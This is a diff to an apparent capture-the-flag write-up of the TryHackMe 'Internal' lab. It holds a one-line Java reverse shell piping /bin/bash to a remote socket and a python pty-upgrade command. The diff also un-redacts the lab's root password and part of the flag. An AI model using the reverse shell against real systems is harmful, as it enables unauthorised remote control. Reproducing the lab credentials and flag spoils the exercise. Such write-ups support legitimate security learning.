@@ -198,27 +198,36 @@ String cmd="/bin/bash";
 Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new Socket(host,port);InputStream pi=p.getInputStream(),pe=p.getErrorStream(), si=s.getInputStream();OutputStream po=p.getOutputStream(),so=s.getOutputStream();while(!s.isClosed()){while(pi.available()>0)so.write(pi.read());while(pe.available()>0)so.write(pe.read());while(si.available()>0)po.write(si.read());so.flush();po.flush();Thread.sleep(50);try {p.exitValue();break;}catch (Exception e){}};p.destroy();s.close();
 ```
 
+After Getting Shell
+```bash
+python -c 'import pty; pty.spawn("/bin/bash")'
+```
+
+
 ### Host Root Compromise
 Enumerating `/opt` inside the Jenkins container uncovered another plaintext credential file:
 
 ```bash
-cat /opt/note.txt
+cd /opt
+ls -la
+cat note.txt
 ```
 
-* **Discovered Credentials:** `root : <REDACTED_PASSWORD>`
+* **Discovered Credentials:** `root : tr0ub13guM!@#123`
 
 Using the recovered password, an SSH connection was established directly to the host as `root`:
 
 ```bash
 ssh root@internal.thm
-cat /root/root.txt
+cd /root
+ls -la
+cat root.txt
 ```
 
-* **Root Flag:** `THM{<REDACTED>}`
+* **Root Flag:** `THM{d0ck3r_d************}`
 
-![Root Flag](PoC/05-root-flag.png)
 
----
+
 
 ## 🛠️ Remediation Recommendations
 
@@ -231,11 +240,4 @@ cat /root/root.txt
 
 ---
 
-## 🧰 Tools Used
 
-* **Nmap** — Network and service discovery
-* **Gobuster** — Web directory brute-forcing
-* **WPScan** — WordPress vulnerability and credential enumeration
-* **Hydra** — HTTP form brute-forcing
-* **SSH** — Local port forwarding and remote access
-* **Netcat** — Reverse shell listener
